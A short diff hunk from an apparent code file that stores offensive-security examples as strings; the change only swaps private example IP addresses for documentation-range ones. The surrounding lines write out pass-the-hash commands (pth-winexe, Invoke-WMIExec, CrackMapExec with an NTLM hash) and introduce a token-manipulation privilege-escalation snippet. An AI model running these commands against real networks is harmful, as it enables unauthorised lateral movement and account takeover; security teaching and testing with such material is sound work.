@@ -52,10 +52,10 @@ pth-winexe -U DOMAIN/user%aad3b435b51404eeaad3b435b51404ee:5fbc3d5fec8206a30f4b6
 
 # Using Invoke-TheHash (PowerShell)
 Import-Module Invoke-TheHash
-Invoke-WMIExec -Target 192.168.1.100 -Username DOMAIN\\user -Hash aad3b435b51404eeaad3b435b51404ee:5fbc3d5fec8206a30f4b6c473d68ae76 -Command "whoami"
+Invoke-WMIExec -Target 192.0.2.100 -Username DOMAIN\\user -Hash aad3b435b51404eeaad3b435b51404ee:5fbc3d5fec8206a30f4b6c473d68ae76 -Command "whoami"
 
 # 3. Alternative using CrackMapExec
-crackmapexec smb 192.168.1.0/24 -u user -H aad3b435b51404eeaad3b435b51404ee:5fbc3d5fec8206a30f4b6c473d68ae76 --shares`
+crackmapexec smb 192.0.2.0/24 -u user -H aad3b435b51404eeaad3b435b51404ee:5fbc3d5fec8206a30f4b6c473d68ae76 --shares`
 
   const tokenManipulationCode = `// Token Manipulation in C#
 // This example shows how to manipulate access tokens for privilege escalation
